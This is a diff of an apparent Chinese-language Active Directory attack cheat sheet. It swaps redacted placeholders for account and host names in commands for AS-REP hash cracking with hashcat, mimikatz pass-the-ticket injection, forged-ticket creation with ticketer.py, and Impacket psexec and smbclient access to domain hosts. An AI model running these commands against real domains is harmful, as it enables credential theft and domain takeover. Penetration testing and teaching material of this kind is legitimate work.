@@ -95,7 +95,7 @@ hashcat -m 18200 asrep.hashes /usr/share/wordlists/rockyou.txt
 # 生成 .kirbi 文件
 
 # 注入指定票据
-.\mimikatz.exe "kerberos::ptt <EMAIL-REDACTED>" "exit"
+.\mimikatz.exe "kerberos::ptt Administrator@krbtgt-CORP.LOCAL.kirbi" "exit"
 klist # 验证
 dir \\DC01\C$
 
@@ -107,8 +107,8 @@ dir \\DC01\C$
 ```bash
 # ── Linux（Impacket）──
 export KRB5CCNAME=/tmp/Administrator.ccache
-psexec.py -k -no-pass CORP.LOCAL/<EMAIL-REDACTED>
-smbclient.py -k CORP.LOCAL/<EMAIL-REDACTED>
+psexec.py -k -no-pass CORP.LOCAL/Administrator@DC01.CORP.LOCAL
+smbclient.py -k CORP.LOCAL/Administrator@DC01.CORP.LOCAL
 ```
 
 ---
@@ -127,7 +127,7 @@ ticketer.py \
  Administrator
 
 export KRB5CCNAME=Administrator.ccache
-smbclient.py -k -no-pass CORP.LOCAL/<EMAIL-REDACTED>
+smbclient.py -k -no-pass CORP.LOCAL/Administrator@fileserver.CORP.LOCAL
 ```
 
 ```powershell
